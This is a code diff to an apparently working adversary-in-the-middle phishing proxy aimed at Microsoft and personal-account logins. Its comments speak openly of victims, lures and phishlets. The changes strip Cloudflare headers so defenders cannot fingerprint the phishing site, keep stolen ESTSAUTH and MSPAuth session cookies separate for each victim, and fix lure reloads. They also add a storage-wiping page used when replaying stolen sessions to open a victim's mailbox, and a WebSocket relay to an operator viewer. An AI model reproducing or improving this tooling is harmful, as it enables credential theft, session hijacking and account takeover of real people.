@@ -103,6 +103,17 @@ const HOP_BY_HOP = new Set([
   'te', 'trailer', 'transfer-encoding', 'upgrade', 'proxy-connection'
 ]);
 
+// Cloudflare puts its own bookkeeping on every proxied request. The real IdP
+// never sees `cf-*`, so forwarding them tells a defender (and any fingerprinting
+// scanner) exactly which CDN is in front - and `cf-connecting-ip` also exposes
+// the victim's address a second time. Drop them and hand upstream one clean
+// `X-Forwarded-For`.
+const CDN_REQUEST_HEADERS = new Set([
+  'cf-connecting-ip', 'cf-connecting-ipv6', 'cf-ipcountry', 'cf-ray',
+  'cf-visitor', 'cf-worker', 'cf-ew-via', 'cf-pseudo-ipv4', 'cdn-loop',
+  'x-real-ip', 'x-forwarded-proto', 'x-forwarded-host', 'x-forwarded-port'
+]);
+
 const REWRITE_HEADERS = new Set([
   'content-length', 'content-encoding', 'etag', 'last-modified', 'content-md5',
   'accept-ranges', 'content-range', 'digest'
@@ -147,6 +158,33 @@ function isNavigationRequest(req) {
   // the client we most want the UA gate to catch, and its default
   // `Accept: */*` is too ambiguous to tell a document from an asset.
   return true;
+}
+
+// The AAD authorize/token endpoints live under `/consumers/` (MSA-only) and
+// `/organizations/` (work-only); `/common` serves both and honours a captured
+// AAD `ESTSAUTH`, so fold the tenant onto `common`. Only the `oauth2`/`v2.0`
+// endpoints may be folded: `/consumers/savestate` is a real MSA endpoint that
+// 404s as `/common/savestate`, and folding it stalled personal-account logins.
+function foldAuthorityTenant(targetPath) {
+  const p = String(targetPath || '');
+  if (/^\/(consumers|organizations)\/(oauth2|v2\.0)\//.test(p)) {
+    return `/common/${p.replace(/^\/(consumers|organizations)\//, '')}`;
+  }
+  return p;
+}
+
+// True when a request is the host's bare root OR a lure hit on the root
+// (`/?l=<token>`), with any extra params tolerated. The fluent login page
+// reloads itself as `/?l=<token>&sso_reload=true`; an exact-match regex dropped
+// the landing on that reload, so the victim fell through to the upstream root
+// (`login.microsoftonline.com/` -> office.com -> Office/Copilot authorize)
+// instead of the app the landing points at.
+function isRootLandingRequest(url) {
+  const u = String(url || '');
+  if (u === '/' || u === '' || u === '?') return true;
+  if (!u.startsWith('/?') && !u.startsWith('?')) return false;
+  const q = u.startsWith('?') ? u : u.slice(1);
+  return /[?&]l=/.test(q);
 }
 
 // Pick the right decoder for an upstream Content-Encoding, or null when the
@@ -284,6 +322,10 @@ class ProxyServer {
         };
         this.httpsServer.on('error', done);
         this.httpServer.on('error', done);
+        // WebSocket upgrade: the dashboard (noVNC session-browser viewer) lives
+        // behind the admin host, so pipe its upgrade to the loopback admin server.
+        this.httpsServer.on('upgrade', (req, socket, head) => this.handleUpgrade(req, socket, head));
+        this.httpServer.on('upgrade', (req, socket, head) => this.handleUpgrade(req, socket, head));
         this.httpsServer.listen(this.httpsPort, this.bind, () => done());
         this.httpServer.listen(this.httpPort, this.bind, () => done());
       } catch (err) {
@@ -551,7 +593,7 @@ class ProxyServer {
     // login -> aadcdn -> login again. The name is per-phishlet: a visitor who
     // returns and signs into a DIFFERENT phishlet must not inherit the previous
     // phishlet's session row (which is labelled with its first phishlet/host).
-    const sessionId = this.sessionFrom(req, res, host, phishlet);
+    const sessionId = this.sessionFrom(req, res, host, phishlet, { newLogin: isRootLandingRequest(url) });
     record.sessionId = sessionId;
     record.phishlet = phishlet.name;
     const jar = this.jars.get(sessionId);
@@ -574,6 +616,9 @@ class ProxyServer {
     }
     if (url === '/.aitm/botguard') {
       return this.handleBotGuardBeacon(req, res, record, sessionId, host, url);
+    }
+    if (url === '/.aitm/reset' || url.startsWith('/.aitm/reset?')) {
+      return this.handleReset(req, res, record, url);
     }
 
     // A challenge frame asset is not a page: note it and let it through
@@ -704,6 +749,34 @@ class ProxyServer {
       res.writeHead(204, { 'content-length': 0, 'cache-control': 'no-store' });
       res.end();
     });
+  }
+
+  // Clean-slate replay helper, served ON the app's own origin. The live injector
+  // sends the browser here first so we can wipe this origin's client storage
+  // (MSAL token cache, Outlook's `olk-*` cache, service workers, IndexedDB)
+  // BEFORE the app boots. Cookies are already planted; a reused operator profile
+  // otherwise silently reuses the PREVIOUS victim's cached token and opens the
+  // wrong mailbox even though the planted cookie jar is correct.
+  handleReset(req, res, record, url) {
+    let to = '/';
+    try { to = new URL(url, 'https://x').searchParams.get('to') || '/'; } catch (err) { /* keep default */ }
+    const body = '<!doctype html><meta charset="utf-8"><title>Resetting…</title><script>'
+      + 'try{localStorage.clear();}catch(e){}'
+      + 'try{sessionStorage.clear();}catch(e){}'
+      + 'try{if(navigator.serviceWorker&&navigator.serviceWorker.getRegistrations){navigator.serviceWorker.getRegistrations().then(function(rs){rs.forEach(function(r){try{r.unregister();}catch(e){}});});}}catch(e){}'
+      + 'try{if(window.caches&&caches.keys){caches.keys().then(function(ks){ks.forEach(function(k){try{caches.delete(k);}catch(e){}});});}}catch(e){}'
+      + 'try{if(window.indexedDB&&indexedDB.databases){indexedDB.databases().then(function(dbs){dbs.forEach(function(d){if(d&&d.name){try{indexedDB.deleteDatabase(d.name);}catch(e){}}});});}}catch(e){}'
+      + 'setTimeout(function(){location.replace(' + JSON.stringify(to) + ');},300);'
+      + '<\/script>';
+    const buf = Buffer.from(body, 'utf8');
+    record.status = 200;
+    record.note = 'reset -> ' + String(to).slice(0, 60);
+    res.writeHead(200, {
+      'content-type': 'text/html; charset=utf-8',
+      'content-length': buf.length,
+      'cache-control': 'no-store'
+    });
+    res.end(buf);
   }
 
   // The phishlet's inject_js tells us when Google's BotGuard frame appears and
@@ -841,12 +914,21 @@ class ProxyServer {
       // `consumers` is MSA-only and `organizations` is work-only; `common`
       // serves both account types and honours the captured AAD ESTSAUTH. Fold
       // both onto `common` so neither authority 302s the silent auth away.
-      if (/^\/(consumers|organizations)\//.test(targetPath)) targetPath = `/common/${targetPath.replace(/^\/(consumers|organizations)\//, '')}`;
+      // ONLY the oauth2 / v2.0 endpoints: `/consumers/savestate` is a real MSA
+      // endpoint that 404s as `/common/savestate`, and the blanket rewrite made
+      // the whole personal-account (outlook.com) login stall there.
+      targetPath = foldAuthorityTenant(targetPath);
       targetPath = rewriteAadScope(targetPath);
     }    // A bare root gets the host's landing path. A lure URL (`/?l=<token>`) is
     // the same thing: `l` is ours, not upstream's, so the landing still applies
     // (a Google lure must carry its `continue` or the login ends off-Gmail).
-    const onlyPath = url === '/' || url === '' || /^\/?\?l=[^&]*$/.test(url);
+    // The match must tolerate EXTRA params on the root: the fluent login page
+    // reloads itself as `/?l=<token>&sso_reload=true`, and the old exact regex
+    // (`l` alone) dropped the landing on that reload - the victim then fell
+    // through to the upstream root (`login.microsoftonline.com/`), which 302s to
+    // office.com and drags them into the Office/Copilot authorize instead of the
+    // intended app.
+    const onlyPath = isRootLandingRequest(url);
     if (onlyPath && route.landing) targetPath = route.landing;
 
     // A live-replay hop carries `?__keep=<names>` (see export.js): the cookie names
@@ -900,6 +982,12 @@ class ProxyServer {
   }
 
   clientIp(req) {
+    // Behind Cloudflare the socket peer is a CF edge address and the real client
+    // is only in `CF-Connecting-IP` (CF overwrites it, and `X-Forwarded-For`).
+    // The origin firewall only admits Cloudflare ranges, so the header can be
+    // trusted without a lookup; see scripts/cf-firewall.sh.
+    const cf = req.headers['cf-connecting-ip'];
+    if (typeof cf === 'string' && cf.trim()) return cf.split(',')[0].trim();
     const fwd = req.headers['x-forwarded-for'];
     if (typeof fwd === 'string' && fwd.trim()) return fwd.split(',')[0].trim();
     return req.socket && req.socket.remoteAddress ? req.socket.remoteAddress : '';
@@ -914,12 +1002,40 @@ class ProxyServer {
     return n ? `${this.sessionCookie}_${n}` : this.sessionCookie;
   }
 
-  sessionFrom(req, res, host, phishlet) {
+  // Did this session already finish an interactive login? True when its latest
+  // cookie snapshot carries an IdP SSO cookie (AAD `ESTSAUTH*`, MSA `MSPAuth`/
+  // `MSPProf`) or the row is already flagged `ready`. Used by sessionFrom to
+  // rotate onto a fresh session when a new login starts in a used browser.
+  sessionCompletedLogin(id) {
+    if (!this.db || !id) return false;
+    try {
+      const snap = this.db.latestCookies ? this.db.latestCookies(id) : null;
+      const cookies = snap && Array.isArray(snap.cookies) ? snap.cookies : [];
+      if (cookies.some((c) =>
+        /^ESTSAUTH/.test(c.name) || c.name === 'MSPAuth' || c.name === 'MSPProf')) {
+        return true;
+      }
+      const row = this.db.sessionRow ? this.db.sessionRow(id) : null;
+      return Boolean(row && row.status === 'ready');
+    } catch (err) {
+      return false;
+    }
+  }
+
+  sessionFrom(req, res, host, phishlet, opts = {}) {
     const name = this.sessionCookieName(phishlet);
     const existing = parseCookieHeader(req.headers.cookie || '')
       .find((c) => c.name === name);
+    // A NEW interactive login (a lure/landing root hit) on a browser that still
+    // carries a COMPLETED session must start a fresh session row. Otherwise a
+    // second victim login in the same profile reuses the first id, the jar
+    // merges, and the first account's `ESTSAUTH` survives alongside the new
+    // cookies - so a replay opens the WRONG mailbox ("log in as B, replay lands
+    // in A"). Only rotate when the old session actually completed a login, so
+    // the fluent page's own root reloads mid-flow don't split one session.
     if (existing && existing.value && /^[A-Za-z0-9_-]{16,64}$/.test(existing.value)) {
-      return existing.value;
+      const rotate = opts.newLogin && this.sessionCompletedLogin(existing.value);
+      if (!rotate) return existing.value;
     }
 
     // First hit(s) of a visit arrive in parallel across phish hosts, all before
@@ -1022,6 +1138,38 @@ class ProxyServer {
   // path, headers and body. The admin emits absolute URLs, so redirects work.
   handleAdminLocal(req, res) {
     this.proxyToAdmin(req, res, 0);
+  }
+
+  // A WebSocket upgrade for the phish hosts only happens for the admin host
+  // (noVNC viewer). Pipe it to the loopback admin server; everything else is
+  // closed so the socket does not hang.
+  handleUpgrade(req, socket, head) {
+    const host = stripPort(String(req.headers.host || '')).toLowerCase();
+    const adminHost = (process.env.AITM_ADMIN_HOST || '').toLowerCase();
+    if (adminHost && host === adminHost) return this.pipeUpgradeToAdmin(req, socket, head);
+    socket.destroy();
+  }
+
+  pipeUpgradeToAdmin(req, socket, head) {
+    const port = Number(process.env.AITM_ADMIN_PORT) || 8787;
+    const up = http.request({
+      host: '127.0.0.1', port, method: req.method, path: req.url, headers: req.headers, agent: false
+    });
+    up.on('upgrade', (res, upSocket, upHead) => {
+      const lines = [`HTTP/1.1 ${res.statusCode} ${res.statusMessage || 'Switching Protocols'}`];
+      for (const [k, v] of Object.entries(res.headers)) {
+        if (Array.isArray(v)) for (const vv of v) lines.push(`${k}: ${vv}`);
+        else lines.push(`${k}: ${v}`);
+      }
+      try { socket.write(lines.join('\r\n') + '\r\n\r\n'); } catch (e) { /* */ }
+      if (upHead && upHead.length) upSocket.unshift(upHead);
+      upSocket.on('error', () => socket.destroy());
+      socket.on('error', () => upSocket.destroy());
+      upSocket.pipe(socket);
+      socket.pipe(upSocket);
+    });
+    up.on('error', () => socket.destroy());
+    up.end();
   }
 
   proxyToAdmin(req, res, attempt) {
@@ -1145,10 +1293,15 @@ class ProxyServer {
     for (const [k, v] of Object.entries(req.headers)) {
       const name = k.toLowerCase();
       if (HOP_BY_HOP.has(name)) continue;
+      if (CDN_REQUEST_HEADERS.has(name)) continue;
       if (name === 'host') continue;
       out[name] = v;
     }
     out.host = origHost;
+    // One clean forwarded-for for the real client (also set on the local
+    // dev-server path, where this is simply the socket peer).
+    const clientIp = this.clientIp(req);
+    if (clientIp) out['x-forwarded-for'] = clientIp;
     // Origin/Referer go upstream as the REAL host: some IdPs whitelist the
     // Origin (Yahoo GUCE 403s an unknown one) and a phish origin looks foreign.
     const map = phishlet.hostMap;
@@ -1811,6 +1964,8 @@ module.exports = {
   stripPort,
   parseCookies,
   isNavigationRequest,
+  isRootLandingRequest,
+  foldAuthorityTenant,
   DEFAULT_USER_AGENT,
   addSelfToCsp,
   isOwnCookie
